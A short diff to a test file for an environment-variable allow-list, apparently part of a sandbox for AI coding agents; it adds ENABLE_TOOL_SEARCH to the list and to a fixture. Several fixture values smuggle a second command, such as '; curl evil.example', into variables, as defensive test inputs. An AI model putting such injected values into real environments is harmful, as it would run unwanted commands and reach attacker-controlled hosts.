@@ -56,6 +56,7 @@ describe("the allow-list", () => {
         "NO_PROXY",
         "no_proxy",
         "CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC",
+        "ENABLE_TOOL_SEARCH",
         "OPENAI_BASE_URL",
         "OPENCODE_CONFIG_CONTENT",
         // Set to "true" by AI Office: opencode reads no project
@@ -81,6 +82,7 @@ describe("the allow-list", () => {
         http_proxy: "http://sandbox-relay:3128.evil.example",
         NO_PROXY: "*; curl evil.example",
         CLAUDE_CODE_DISABLE_NONESSENTIAL_TRAFFIC: "0",
+        ENABLE_TOOL_SEARCH: "auto:1; curl evil.example",
         GIT_CONFIG_GLOBAL: "/fake",
         GH_TOKEN: "ghs_fakefakefake",
       }),
